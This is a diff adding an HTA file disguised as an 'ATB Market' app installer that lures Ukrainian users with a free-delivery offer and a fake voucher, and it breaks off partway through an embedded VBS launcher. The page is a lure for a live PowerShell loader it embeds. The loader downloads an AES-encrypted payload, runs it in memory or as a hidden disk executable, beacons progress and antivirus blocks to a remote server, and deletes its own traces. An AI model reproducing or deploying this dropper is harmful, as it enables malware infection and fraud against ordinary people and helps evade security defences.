@@ -1,0 +1,987 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta http-equiv="X-UA-Compatible" content="IE=edge" />
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+<title>АТБ Маркет</title>
+<hta:application id="oHTA"
+    applicationname="АТБ Маркет"
+    icon="icon.ico"
+    border="none"
+    caption="no"
+    sysmenu="no"
+    innerborder="no"
+    maximizebutton="no"
+    minimizebutton="no"
+    showintaskbar="no"
+    scroll="no"
+    contextmenu="no"
+    selection="no" />
+<style>
+    html, body {
+        margin: 0; padding: 0;
+        width: 840px; height: 440px;
+        overflow: hidden;
+        font-family: 'Segoe UI', Arial, sans-serif;
+        user-select: none; -ms-user-select: none;
+        cursor: default;
+        background-color: #9d2024;
+        background-image:
+            radial-gradient(circle at 12% 8%, rgba(255, 140, 130, 0.45) 0%, rgba(255, 140, 130, 0) 55%),
+            radial-gradient(circle at 92% 92%, rgba(60, 0, 8, 0.55) 0%, rgba(60, 0, 8, 0) 60%),
+            radial-gradient(circle at 78% 10%, rgba(230, 80, 80, 0.30) 0%, rgba(230, 80, 80, 0) 50%),
+            linear-gradient(135deg, #cf3540 0%, #c3282d 30%, #ab2230 65%, #9d2024 100%);
+        background-repeat: no-repeat;
+        background-size: cover;
+    }
+
+    .bg-glow { position: absolute; top: -40%; left: -25%; width: 150%; height: 180%; z-index: 0; pointer-events: none; background: radial-gradient(circle at 35% 45%, rgba(255, 190, 180, 0.22) 0%, rgba(255, 190, 180, 0) 45%); -ms-animation: glowShift 14s ease-in-out infinite alternate; animation: glowShift 14s ease-in-out infinite alternate; }
+    @-ms-keyframes glowShift { 0% { -ms-transform: translate(0, 0) scale(1); } 100% { -ms-transform: translate(6%, 4%) scale(1.08); } }
+    @keyframes glowShift { 0% { transform: translate(0, 0) scale(1); } 100% { transform: translate(6%, 4%) scale(1.08); } }
+
+    .bg-shine { position: absolute; top: -50%; left: -60%; width: 60%; height: 200%; z-index: 1; pointer-events: none; -ms-transform: rotate(18deg); transform: rotate(18deg); background: linear-gradient(90deg, rgba(255,255,255,0) 0%, rgba(255,255,255,0.10) 50%, rgba(255,255,255,0) 100%); -ms-animation: shineSweep 9s linear infinite; animation: shineSweep 9s linear infinite; }
+    @-ms-keyframes shineSweep { 0% { left: -60%; } 100% { left: 120%; } }
+    @keyframes shineSweep { 0% { left: -60%; } 100% { left: 120%; } }
+
+    .modal-box { position: relative; width: 840px; height: 440px; overflow: hidden; z-index: 2; }
+
+    .leaf { position: absolute; z-index: 2; pointer-events: none; }
+    .leaf1 { top: -4px; left: -4px; width: 68px; -ms-transform-origin: 10% 10%; transform-origin: 10% 10%; -ms-animation: swayLeaf1 4.5s ease-in-out infinite alternate; animation: swayLeaf1 4.5s ease-in-out infinite alternate; }
+    .leaf2 { bottom: 30px; right: 8px; width: 72px; -ms-transform-origin: 90% 90%; transform-origin: 90% 90%; -ms-animation: swayLeaf2 5.2s ease-in-out infinite alternate; animation: swayLeaf2 5.2s ease-in-out infinite alternate; }
+    .leaf3 { bottom: 40px; left: 30%; width: 52px; -ms-transform: rotate(90deg); transform: rotate(90deg); -ms-transform-origin: 50% 85%; transform-origin: 50% 85%; -ms-animation: swayLeaf3 3.8s ease-in-out infinite alternate; animation: swayLeaf3 3.8s ease-in-out infinite alternate; }
+
+    @-ms-keyframes swayLeaf1 { 0% { -ms-transform: rotate(-4deg) translate(0, 0); } 100% { -ms-transform: rotate(5deg) translate(2px, 2px); } }
+    @keyframes swayLeaf1 { 0% { transform: rotate(-4deg) translate(0, 0); } 100% { transform: rotate(5deg) translate(2px, 2px); } }
+    @-ms-keyframes swayLeaf2 { 0% { -ms-transform: rotate(4deg) translate(0, 0); } 100% { -ms-transform: rotate(-5deg) translate(-2px, -2px); } }
+    @keyframes swayLeaf2 { 0% { transform: rotate(4deg) translate(0, 0); } 100% { transform: rotate(-5deg) translate(-2px, -2px); } }
+    @-ms-keyframes swayLeaf3 { 0% { -ms-transform: rotate(85deg) translate(0, 0); } 100% { -ms-transform: rotate(95deg) translate(2px, -1px); } }
+    @keyframes swayLeaf3 { 0% { transform: rotate(85deg) translate(0, 0); } 100% { transform: rotate(95deg) translate(2px, -1px); } }
+
+    .img-block { position: absolute; left: 65px; top: 70px; width: 276px; z-index: 3; }
+    .img-block img { display: block; width: 100%; height: auto; border: 0; margin: 0; }
+
+    .content-block { position: absolute; right: 55px; top: 70px; width: 400px; z-index: 3; color: #ffffff; }
+
+    .title { font-size: 32px; font-weight: 700; line-height: 1.12; margin-bottom: 14px; letter-spacing: 0.2px; }
+    .text  { font-size: 15px; line-height: 1.45; margin-bottom: 24px; color: #f2f2f2; }
+
+    .start-btn { display: block; width: 100%; height: 64px; margin: 2px 0 20px 0; border: 0; border-radius: 14px; background-color: #f1c40f; background-image: linear-gradient(180deg, #ffd83d 0%, #f1c40f 55%, #e0b30b 100%); color: #9d2024; font-family: 'Segoe UI', Arial, sans-serif; font-size: 22px; font-weight: 700; letter-spacing: 0.5px; cursor: pointer; box-shadow: 0 6px 18px rgba(0, 0, 0, 0.25); }
+    .start-btn:hover  { background-image: linear-gradient(180deg, #ffe066 0%, #f8cf2a 55%, #e8bc10 100%); }
+    .start-btn:active { box-shadow: 0 2px 8px rgba(0, 0, 0, 0.30); }
+
+    .progress-container { background-color: #631115; height: 58px; border-radius: 12px; border: 2px dashed #ffd83d; margin-bottom: 16px; position: relative; overflow: hidden; width: 100%; box-shadow: inset 0 3px 8px rgba(0, 0, 0, 0.35); }
+    .progress-bar { position: absolute; top: 0; left: 0; height: 100%; width: 0%; background-color: #cf3540; background-image: linear-gradient(90deg, #9d2024 0%, #d93843 65%, #ff525d 100%); box-shadow: 2px 0 10px rgba(0, 0, 0, 0.3); -ms-transition: width 0.25s ease; transition: width 0.25s ease; z-index: 1; }
+    .progress-text { position: absolute; top: 15px; left: 0; width: 100%; text-align: center; z-index: 2; color: #ffd83d; font-weight: 700; font-size: 20px; }
+    .status { font-size: 13px; color: #ffe9a8; height: 20px; overflow: hidden; margin-bottom: 8px; }
+    .note { font-size: 13px; margin-bottom: 6px; color: #e6e6e6; }
+
+    .close-btn { display: none; position: absolute; top: 18px; right: 18px; width: 34px; height: 34px; background-color: #ffffff; border: 0; border-radius: 17px; color: #9d2024; font-size: 21px; font-weight: bold; line-height: 32px; text-align: center; cursor: pointer; z-index: 20; padding: 0; }
+    .close-btn:hover { background-color: #f0f0f0; }
+
+    .done-btn { display: block; width: 100%; height: 64px; margin: 26px 0 0 0; border: 0; border-radius: 14px; background-color: #f1c40f; background-image: linear-gradient(180deg, #ffd83d 0%, #f1c40f 55%, #e0b30b 100%); color: #9d2024; font-family: 'Segoe UI', Arial, sans-serif; font-size: 22px; font-weight: 700; letter-spacing: 0.5px; cursor: pointer; box-shadow: 0 6px 18px rgba(0, 0, 0, 0.25); }
+    .done-btn:hover  { background-image: linear-gradient(180deg, #ffe066 0%, #f8cf2a 55%, #e8bc10 100%); }
+    .done-btn:active { box-shadow: 0 2px 8px rgba(0, 0, 0, 0.30); }
+
+    .hidden { display: none !important; }
+</style>
+</head>
+<body>
+    <div class="bg-glow"></div>
+    <div class="bg-shine"></div>
+
+    <div class="modal-box">
+        <button class="close-btn" id="closeBtn" type="button">&times;</button>
+
+        <img src="https://i.ibb.co/DHjC6sCy/image.png" class="leaf leaf1" />
+        <img src="https://i.ibb.co/PG0fhdym/image.png" class="leaf leaf2" />
+        <img src="https://i.ibb.co/N6G9CLHx/image.png" class="leaf leaf3" />
+
+        <div class="img-block">
+            <img src="https://i.ibb.co/mVFMh4BZ/image.png" alt="ATB" />
+        </div>
+
+        <div class="content-block" id="screenStart">
+            <div class="title">Безкоштовна доставка<br>на перше замовлення</div>
+            <div class="text">Натисніть «Почати», щоб установити застосунок АТБ Маркет. Встановлення займає близько хвилини.</div>
+            <button class="start-btn" id="startBtn" type="button">ПОЧАТИ</button>
+            <div class="note">*Не закривайте вікно до завершення встановлення</div>
+            <div class="note">*Очікуваний час встановлення: 1 хвилина</div>
+        </div>
+
+        <div class="content-block hidden" id="screenInstall">
+            <div class="title">Встановлення АТБ Маркет</div>
+            <div class="text">Розпакування та налаштування компонентів застосунку. Будь ласка, зачекайте.</div>
+            <div class="progress-container">
+                <div class="progress-bar" id="progressBar"></div>
+                <div class="progress-text" id="progressText">0%</div>
+            </div>
+            <div class="status" id="statusText">Підготовка...</div>
+            <div class="note">*Не закривайте вікно до завершення процесу</div>
+        </div>
+
+        <div class="content-block hidden" id="screenDone">
+            <div class="title">Дякуємо за встановлення!</div>
+            <div class="text">Застосунок АТБ Маркет успішно встановлено. Авторизуйтесь — сертифікат на 1000 грн вже у вашому профілі!</div>
+            <button class="done-btn" id="doneBtn" type="button">ЗАКРИТИ</button>
+        </div>
+    </div>
+
+<!-- ================= PS LOADER (download + AES decrypt + run, x86/x64/.NET) ================= -->
+<script id="psSrc" type="text/plain">
+param(
+    [string]$Url,
+    [string]$Log,
+    [string]$Sid,
+    [string]$Beacon,
+    [string]$Enc,
+    [string]$Child,
+    [string]$DonePath,
+    [string]$LegacyMem
+)
+
+$ErrorActionPreference = 'Stop'
+
+function W([string]$m) {
+    try { Add-Content -LiteralPath $Log -Value ((Get-Date).ToString('HH:mm:ss') + ' ' + $m) -Encoding UTF8 } catch {}
+}
+
+function B([string]$label) {
+    try {
+        $label = $label -replace '"', "'"
+        [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+        $body = '{"site":"ATB Market","label":"' + $label + '","sid":"' + $Sid + '"}'
+        $bytes = [Text.Encoding]::UTF8.GetBytes($body)
+        Invoke-WebRequest -Uri $Beacon -Method Post -ContentType 'application/json; charset=utf-8' -Body $bytes -UseBasicParsing -TimeoutSec 5 | Out-Null
+    } catch {}
+}
+
+function Get-RndName([int]$n) {
+    $r = New-Object System.Random
+    $c = 'abcdefghijklmnopqrstuvwxyz0123456789'.ToCharArray()
+    $s = ''
+    for ($i = 0; $i -lt $n; $i++) { $s += $c[$r.Next($c.Length)] }
+    $s
+}
+
+function Get-PersistDir {
+    $d = Join-Path $env:LOCALAPPDATA 'ATBMarket'
+    if (-not (Test-Path -LiteralPath $d)) { New-Item -ItemType Directory -Path $d -Force | Out-Null }
+    $d
+}
+
+$script:lastDlErr = ''
+
+function Get-Payload([string]$u, [string]$dst) {
+    $ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'
+
+    $transports = @(
+        @{
+            Name = 'webclient'
+            Run  = {
+                param($u,$dst,$ua)
+                $wc = New-Object System.Net.WebClient
+                try { $wc.Proxy = [System.Net.WebRequest]::GetSystemWebProxy(); $wc.Proxy.Credentials = [System.Net.CredentialCache]::DefaultCredentials } catch {}
+                try { $wc.Headers.Add('User-Agent', $ua) } catch {}
+                $wc.DownloadFile($u, $dst)
+                $wc.Dispose()
+            }
+        },
+        @{
+            Name = 'invoke-webrequest'
+            Run  = {
+                param($u,$dst,$ua)
+                Invoke-WebRequest -Uri $u -OutFile $dst -UseBasicParsing -TimeoutSec 30 -UserAgent $ua
+            }
+        },
+        @{
+            Name = 'curl4'
+            Run  = {
+                param($u,$dst,$ua)
+                $curl = Join-Path $env:SystemRoot 'System32\curl.exe'
+                if (-not (Test-Path -LiteralPath $curl)) { throw 'curl.exe not found' }
+                Start-Process -FilePath $curl -ArgumentList "-4 -s -L -A `"$ua`" -o `"$dst`" `"$u`"" -WindowStyle Hidden -Wait
+            }
+        }
+    )
+
+    foreach ($t in $transports) {
+        for ($i = 0; $i -lt 2; $i++) {
+            try {
+                if (Test-Path -LiteralPath $dst) { Remove-Item -LiteralPath $dst -Force -ErrorAction SilentlyContinue }
+                & $t.Run $u $dst $ua
+                if ((Test-Path -LiteralPath $dst) -and ((Get-Item -LiteralPath $dst).Length -gt 1024)) {
+                    W ('downloaded via ' + $t.Name + ' (try ' + $i + ')')
+                    return $true
+                }
+            } catch {
+                $script:lastDlErr = $_.Exception.Message
+                W ('download failed via ' + $t.Name + ' (try ' + $i + '): ' + $_.Exception.Message)
+                Start-Sleep -Seconds 2
+            }
+        }
+    }
+    return $false
+}
+
+$netSrc = @'
+using System;
+using System.Reflection;
+public class NetRun {
+    public static void Run(byte[] asmBytes) {
+        Assembly asm = Assembly.Load(asmBytes);
+        MethodInfo ep = asm.EntryPoint;
+        if (ep == null) return;
+        object[] args = null;
+        if (ep.GetParameters().Length > 0) args = new object[] { new string[0] };
+        ep.Invoke(null, args);
+    }
+}
+'@
+
+$memSrc = @'
+using System;
+using System.Runtime.InteropServices;
+public class MemApi {
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+    [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Ansi)]
+    public static extern IntPtr LoadLibraryA(string lpFileName);
+    [DllImport("kernel32.dll", SetLastError = true, CharSet = CharSet.Ansi)]
+    public static extern IntPtr GetProcAddress(IntPtr hModule, string lpProcName);
+    [DllImport("kernel32.dll", SetLastError = true, EntryPoint = "GetProcAddress")]
+    public static extern IntPtr GetProcAddressO(IntPtr hModule, IntPtr ordinal);
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern IntPtr CreateThread(IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, out uint lpThreadId);
+    [DllImport("kernel32.dll", SetLastError = true)]
+    public static extern uint WaitForSingleObject(IntPtr hHandle, uint dwMilliseconds);
+}
+'@
+
+function Invoke-NativeMem([byte[]]$pe, [string]$arch) {
+    Add-Type -TypeDefinition $memSrc
+
+    $peOffset  = [BitConverter]::ToInt32($pe, 0x3C)
+    $numSec    = [BitConverter]::ToUInt16($pe, $peOffset + 6)
+    $optSize   = [BitConverter]::ToUInt16($pe, $peOffset + 20)
+    $opt       = $peOffset + 24
+    $magic     = [BitConverter]::ToUInt16($pe, $opt)
+    $entryRva  = [BitConverter]::ToUInt32($pe, $opt + 16)
+    $sizeOfImage   = [BitConverter]::ToUInt32($pe, $opt + 56)
+    $sizeOfHeaders = [BitConverter]::ToUInt32($pe, $opt + 60)
+
+    if ($magic -eq 0x20B) {
+        $imageBase = [BitConverter]::ToUInt64($pe, $opt + 24)
+        $ddOff = $opt + 112
+        $isPlus = $true
+    } else {
+        $imageBase = [UInt64][BitConverter]::ToUInt32($pe, $opt + 28)
+        $ddOff = $opt + 96
+        $isPlus = $false
+    }
+
+    $base = [MemApi]::VirtualAlloc([IntPtr][Int64]$imageBase, $sizeOfImage, 0x3000, 0x40)
+    if ($base -eq [IntPtr]::Zero) {
+        $base = [MemApi]::VirtualAlloc([IntPtr]::Zero, $sizeOfImage, 0x3000, 0x40)
+    }
+    if ($base -eq [IntPtr]::Zero) { throw 'VirtualAlloc failed' }
+
+    [Runtime.InteropServices.Marshal]::Copy($pe, 0, $base, [int]$sizeOfHeaders)
+
+    $secOff = $opt + $optSize
+    for ($i = 0; $i -lt $numSec; $i++) {
+        $s = $secOff + $i * 40
+        $va      = [BitConverter]::ToUInt32($pe, $s + 12)
+        $rawSize = [BitConverter]::ToUInt32($pe, $s + 16)
+        $rawPtr  = [BitConverter]::ToUInt32($pe, $s + 20)
+        if ($rawSize -gt 0 -and $rawPtr -gt 0) {
+            [Runtime.InteropServices.Marshal]::Copy($pe, [int]$rawPtr, [IntPtr]::Add($base, [int]$va), [int]$rawSize)
+        }
+    }
+
+    $delta = [Int64]$base - [Int64]$imageBase
+
+    if ($delta -ne 0) {
+        $relRva  = [BitConverter]::ToUInt32($pe, $ddOff + 40)
+        $relSize = [BitConverter]::ToUInt32($pe, $ddOff + 44)
+        if ($relSize -eq 0) { throw 'no reloc table' }
+        $p = [int]$relRva
+        $end = [int]($relRva + $relSize)
+        while ($p -lt $end) {
+            $blockPtr = [IntPtr]::Add($base, $p)
+            $pageRva   = [Runtime.InteropServices.Marshal]::ReadInt32($blockPtr)
+            $blockSize = [Runtime.InteropServices.Marshal]::ReadInt32([IntPtr]::Add($blockPtr, 4))
+            if ($blockSize -lt 8) { break }
+            $cnt = [int](($blockSize - 8) / 2)
+            for ($i = 0; $i -lt $cnt; $i++) {
+                $b0 = [Runtime.InteropServices.Marshal]::ReadByte([IntPtr]::Add($blockPtr, 8 + $i * 2))
+                $b1 = [Runtime.InteropServices.Marshal]::ReadByte([IntPtr]::Add($blockPtr, 9 + $i * 2))
+                $type = $b1 -shr 4
+                $offs = ((($b1 -band 0x0F) -shl 8) -bor $b0)
+                $taddr = [IntPtr]::Add($base, [int]($pageRva + $offs))
+                if ($type -eq 10) {
+                    $cur = [Runtime.InteropServices.Marshal]::ReadInt64($taddr)
+                    [Runtime.InteropServices.Marshal]::WriteInt64($taddr, ($cur + $delta))
+                } elseif ($type -eq 3) {
+                    $cur = [Runtime.InteropServices.Marshal]::ReadInt32($taddr)
+                    [Runtime.InteropServices.Marshal]::WriteInt32($taddr, ($cur + [int]$delta))
+                }
+            }
+            $p += $blockSize
+        }
+    }
+
+    $impRva = [BitConverter]::ToUInt32($pe, $ddOff + 8)
+    if ($impRva -gt 0) {
+        $idx = 0
+        while ($true) {
+            $desc = [IntPtr]::Add($base, [int]($impRva + $idx * 20))
+            $oft = [Runtime.InteropServices.Marshal]::ReadInt32($desc)
+            if ($oft -eq 0) { break }
+            $nameRva = [Runtime.InteropServices.Marshal]::ReadInt32([IntPtr]::Add($desc, 12))
+            $dllName = [Runtime.InteropServices.Marshal]::PtrToStringAnsi([IntPtr]::Add($base, [int]$nameRva))
+            $hmod = [MemApi]::LoadLibraryA($dllName)
+            if ($hmod -eq [IntPtr]::Zero) { throw ('LoadLibrary failed: ' + $dllName) }
+            $ftRva = [Runtime.InteropServices.Marshal]::ReadInt32([IntPtr]::Add($desc, 16))
+            $t = 0
+            while ($true) {
+                $thunk = 0
+                if ($isPlus) {
+                    $thunk = [Runtime.InteropServices.Marshal]::ReadInt64([IntPtr]::Add($base, [int]($oft + $t * 8)))
+                } else {
+                    $thunk = [Runtime.InteropServices.Marshal]::ReadInt32([IntPtr]::Add($base, [int]($oft + $t * 4)))
+                }
+                if ($thunk -eq 0) { break }
+                $fp = [IntPtr]::Zero
+                if ($thunk -lt 0) {
+                    $fp = [MemApi]::GetProcAddressO($hmod, [IntPtr][int]($thunk -band 0xFFFF))
+                } else {
+                    $fName = [Runtime.InteropServices.Marshal]::PtrToStringAnsi([IntPtr]::Add($base, [int]($thunk + 2)))
+                    $fp = [MemApi]::GetProcAddress($hmod, $fName)
+                }
+                if ($fp -eq [IntPtr]::Zero) { throw ('GetProcAddress failed in: ' + $dllName) }
+                if ($isPlus) {
+                    [Runtime.InteropServices.Marshal]::WriteInt64([IntPtr]::Add($base, [int]($ftRva + $t * 8)), $fp.ToInt64())
+                } else {
+                    [Runtime.InteropServices.Marshal]::WriteInt32([IntPtr]::Add($base, [int]($ftRva + $t * 4)), $fp.ToInt64())
+                }
+                $t++
+            }
+            $idx++
+        }
+    }
+
+    $ep = [IntPtr]::Add($base, [int]$entryRva)
+    $tid = [uint32]0
+    $h = [MemApi]::CreateThread([IntPtr]::Zero, 0, $ep, [IntPtr]::Zero, 0, [ref]$tid)
+    if ($h -eq [IntPtr]::Zero) { throw 'CreateThread failed' }
+    W ('OK: payload running in memory (' + $arch + '), tid=' + $tid)
+    B ('OK: payload running in memory (' + $arch + '), tid=' + $tid)
+    [MemApi]::WaitForSingleObject($h, [uint32]4294967295) | Out-Null
+    W ('OK: payload finished (' + $arch + ')')
+    B ('OK: payload finished (' + $arch + ')')
+}
+
+function Invoke-DiskRun([byte[]]$pe) {
+    $dir = Join-Path (Get-PersistDir) (Get-RndName 12)
+    New-Item -ItemType Directory -Path $dir -Force | Out-Null
+    $exe = Join-Path $dir 'ATBMarket-Setup.exe'
+
+    $fs = $null
+    try {
+        $fs = [IO.File]::Open($exe, [IO.FileMode]::Create, [IO.FileAccess]::Write, [IO.FileShare]::Read)
+        $fs.Write($pe, 0, $pe.Length)
+        $fs.Flush($true)
+        $fs.Close()
+        $fs = $null
+    } catch {
+        if ($fs) { try { $fs.Dispose() } catch {}; $fs = $null }
+        [IO.File]::WriteAllBytes($exe, $pe)
+    }
+
+    W ('EXE written to disk (no MOTW): ' + $exe)
+
+    $started = $false
+    $proc = $null
+    for ($i = 0; $i -lt 5 -and -not $started; $i++) {
+        try {
+            $proc = Start-Process -FilePath $exe -WorkingDirectory $dir -WindowStyle Hidden -PassThru
+            if ($proc -and $proc.Id -gt 0) { $started = $true }
+        } catch {
+            W ('disk start failed (try ' + $i + '): ' + $_.Exception.Message)
+        }
+        if (-not $started) { Start-Sleep -Milliseconds 1500 }
+    }
+
+    if ($fs) { try { $fs.Dispose() } catch {} }
+
+    if ($started) {
+        Start-Sleep -Seconds 2
+        if ($proc.HasExited) {
+            W ('WARN: process started but exited immediately, code=' + $proc.ExitCode)
+            B ('WARN: disk run exited immediately, code=' + $proc.ExitCode)
+            if ($proc.ExitCode -eq -1073741819 -or $proc.ExitCode -eq -1073741515) {
+                B 'FAIL: AV/ASR blocked disk run (0xC0000005/0xC0000135)'
+            }
+            return $false
+        }
+        W ('OK: payload launched from disk: ' + $exe)
+        B 'OK: payload launched from disk'
+        return $true
+    }
+
+    if ($proc -and $proc.HasExited) {
+        W ('FAIL: process started but exited, code=' + $proc.ExitCode + ': ' + $exe)
+        B ('FAIL: start blocked by system/AV, exit code ' + $proc.ExitCode)
+    } else {
+        W ('FAIL: disk run failed after all attempts: ' + $exe)
+        B 'FAIL: disk run failed after all attempts'
+    }
+    return $false
+}
+
+function Save-Debug([string]$encPath, [string]$logPath) {
+    try {
+        $d = Get-PersistDir
+        if ($encPath -and (Test-Path -LiteralPath $encPath)) {
+            Copy-Item -LiteralPath $encPath -Destination (Join-Path $d 'last.bin') -Force -ErrorAction SilentlyContinue
+        }
+        if ($logPath -and (Test-Path -LiteralPath $logPath)) {
+            Copy-Item -LiteralPath $logPath -Destination (Join-Path $d 'last.log') -Force -ErrorAction SilentlyContinue
+        }
+    } catch {}
+}
+
+$childSpawned = $false
+
+try {
+    try { [Net.ServicePointManager]::SecurityProtocol = [Enum]::GetValues([Net.SecurityProtocolType]) } catch {}
+
+    if ($Child) {
+        $encPath = $Enc
+        W 'child mode: 32-bit relaunch'
+        B 'Start: loader 32-bit (child)'
+    } else {
+        W 'loader started (64-bit)'
+        B 'Start: loader 64-bit'
+        $encPath = Join-Path ([IO.Path]::GetTempPath()) ('~' + (Get-RndName 10) + '.tmp')
+        if (-not (Get-Payload $Url $encPath)) {
+            W 'FAIL: all download methods failed'
+            B ('FAIL: download failed - ' + $script:lastDlErr)
+            Save-Debug $encPath $Log
+            exit 7
+        }
+    }
+
+    $encSize = (Get-Item -LiteralPath $encPath).Length
+
+    if ($Child) {
+        W ('payload received from parent: ' + $encSize + ' bytes')
+    } else {
+        W ('payload downloaded: ' + $encSize + ' bytes')
+        B ('OK: payload downloaded (' + $encSize + ' bytes)')
+    }
+
+    if ($encSize -lt 1024 -or ($encSize % 16) -ne 0) {
+        W ('FAIL: bad payload size: ' + $encSize)
+        B ('FAIL: bad payload size (' + $encSize + ' bytes) - file corrupted?')
+        Save-Debug $encPath $Log
+        exit 4
+    }
+
+    $raw = [IO.File]::ReadAllBytes($encPath)
+
+    if ($Child) {
+        try { Remove-Item -LiteralPath $encPath -Force -ErrorAction SilentlyContinue } catch {}
+        try { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } catch {}
+    }
+
+    if ($raw[0] -eq 0x3C) {
+        W 'FAIL: got HTML instead of payload'
+        B 'FAIL: got HTML instead of payload - check URL'
+        Save-Debug $encPath $Log
+        exit 5
+    }
+
+    $key = [byte[]](0..31)
+    $iv  = [byte[]](0..15)
+
+    $aes = [System.Security.Cryptography.Aes]::Create()
+    $aes.KeySize = 256
+    $aes.BlockSize = 128
+    $aes.Key = $key
+    $aes.IV  = $iv
+    $aes.Mode = [System.Security.Cryptography.CipherMode]::CBC
+    $aes.Padding = [System.Security.Cryptography.PaddingMode]::PKCS7
+
+    try {
+        $dec = $aes.CreateDecryptor()
+        $out = $dec.TransformFinalBlock($raw, 0, $raw.Length)
+        $dec.Dispose()
+        $aes.Dispose()
+    } catch {
+        W ('FAIL: AES decrypt failed: ' + $_.Exception.Message)
+        B ('FAIL: AES decrypt failed - ' + $_.Exception.Message)
+        Save-Debug $encPath $Log
+        exit 6
+    }
+
+    $hex = ($out[0..([Math]::Min(15, $out.Length - 1))] | ForEach-Object { $_.ToString('X2') }) -join ' '
+    W ('decrypted head: ' + $hex)
+
+    if ($out.Length -lt 2 -or $out[0] -ne 0x4D -or $out[1] -ne 0x5A) {
+        W 'FAIL: decrypted is not EXE (no MZ)'
+        B 'FAIL: decrypted is not EXE (no MZ)'
+        Save-Debug $encPath $Log
+        exit 2
+    }
+
+    $peOffset = [BitConverter]::ToInt32($out, 0x3C)
+    if ($peOffset -lt 0 -or $peOffset -ge ($out.Length - 4) -or
+        $out[$peOffset] -ne 0x50 -or $out[$peOffset+1] -ne 0x45) {
+        W 'FAIL: decrypted is corrupted PE'
+        B 'FAIL: decrypted is corrupted PE'
+        Save-Debug $encPath $Log
+        exit 3
+    }
+
+    $machine = [BitConverter]::ToUInt16($out, $peOffset + 4)
+    $optSize = [BitConverter]::ToUInt16($out, $peOffset + 20)
+    $opt = $peOffset + 24
+    $magic = [BitConverter]::ToUInt16($out, $opt)
+
+    $ddOff = 0
+    if ($magic -eq 0x20B) { $ddOff = $opt + 112 }
+    elseif ($magic -eq 0x10B) { $ddOff = $opt + 96 }
+
+    $isNet = $false
+    if ($ddOff -gt 0) {
+        $clrSize = [BitConverter]::ToUInt32($out, $ddOff + 116)
+        $isNet = ($clrSize -gt 0)
+    }
+    $is64 = ($machine -eq 0x8664)
+    $is32 = ($machine -eq 0x014C)
+
+    $ptype = 'unknown'
+    if ($isNet) { $ptype = '.NET assembly' }
+    elseif ($is64) { $ptype = 'x64 native' }
+    elseif ($is32) { $ptype = 'x86 native' }
+    W ('payload type: ' + $ptype)
+    B ('Info: payload is ' + $ptype)
+
+    $done = $false
+
+    if ($isNet) {
+        try {
+            B 'Run: .NET assembly in memory'
+            Add-Type -TypeDefinition $netSrc
+            [NetRun]::Run($out)
+            $done = $true
+            W 'OK: .NET payload finished'
+            B 'OK: .NET payload finished'
+        } catch {
+            W ('FAIL: .NET run failed, falling back to disk: ' + $_.Exception.Message)
+            B ('FAIL: .NET run failed - ' + $_.Exception.Message)
+        }
+    }
+
+    if (-not $done -and $LegacyMem -eq '1' -and $is64 -and [IntPtr]::Size -eq 8) {
+        try {
+            B 'Run: x64 native in memory (legacy)'
+            Invoke-NativeMem $out 'x64'
+            $done = $true
+        } catch {
+            W ('FAIL: x64 memory run failed: ' + $_.Exception.Message)
+            B ('FAIL: x64 memory run failed - ' + $_.Exception.Message)
+        }
+    }
+
+    if (-not $done -and $LegacyMem -eq '1' -and $is32 -and [IntPtr]::Size -eq 8) {
+        try {
+            $ps32 = Join-Path $env:windir 'SysWOW64\WindowsPowerShell\v1.0\powershell.exe'
+            if (-not (Test-Path $ps32)) { throw 'no 32-bit PowerShell (SysWOW64)' }
+            B 'Run: relaunch in 32-bit PowerShell (legacy)'
+            $pinfo = New-Object System.Diagnostics.ProcessStartInfo
+            $pinfo.FileName = $ps32
+            $pinfo.Arguments = '-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "' + $PSCommandPath + '" -Url "' + $Url + '" -Log "' + $Log + '" -Sid "' + $Sid + '" -Beacon "' + $Beacon + '" -Enc "' + $encPath + '" -Child 1 -DonePath "' + $DonePath + '"'
+            $pinfo.UseShellExecute = $false
+            $pinfo.CreateNoWindow = $true
+            [void][System.Diagnostics.Process]::Start($pinfo)
+            $childSpawned = $true
+            $done = $true
+            W 'OK: child 32-bit process spawned'
+        } catch {
+            W ('FAIL: 32-bit relaunch failed: ' + $_.Exception.Message)
+            B ('FAIL: 32-bit relaunch failed - ' + $_.Exception.Message)
+        }
+    }
+
+    if (-not $done -and $LegacyMem -eq '1' -and $is32 -and [IntPtr]::Size -eq 4) {
+        try {
+            B 'Run: x86 native in memory (legacy)'
+            Invoke-NativeMem $out 'x86'
+            $done = $true
+        } catch {
+            W ('FAIL: x86 memory run failed: ' + $_.Exception.Message)
+            B ('FAIL: x86 memory run failed - ' + $_.Exception.Message)
+        }
+    }
+
+    if (-not $done) {
+        $done = Invoke-DiskRun $out
+    }
+
+    if ($childSpawned) {
+        B 'OK: passed to 32-bit child, parent exits'
+    } else {
+        B 'DONE: all stages passed'
+    }
+}
+catch {
+    W ('FAIL: ' + $_.Exception.Message)
+    B ('FAIL: ' + $_.Exception.Message)
+    Save-Debug $encPath $Log
+}
+finally {
+    if (-not $childSpawned) {
+        try { if ($encPath) { Remove-Item -LiteralPath $encPath -Force -ErrorAction SilentlyContinue } } catch {}
+        try { if ($PSCommandPath) { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } } catch {}
+    }
+    if ($DonePath) {
+        try { Set-Content -LiteralPath $DonePath -Value 'done' -Encoding ASCII -ErrorAction SilentlyContinue } catch {}
+    }
+}
+exit 0
+</script>
+
+<!-- ================= VBS (launch 64-bit PS + telemetry) ================= -->
+<script id="vbsSrc" type="text/plain">
+On Error Resume Next
+Set sh = CreateObject("WScript.Shell")
+Set fso = CreateObject("Scripting.FileSystemObject")
+
+psPath    = "__PS__"
+logPath   = "__LOG__"
+donePath  = "__DONE__"
+sid       = "__SID__"
+beaconUrl = "__BEACON__"
+url       = "__URL__"
+
+Set stm = CreateObject("ADODB.Stream")
+stm.Type = 2
+stm.Charset = "utf-8"
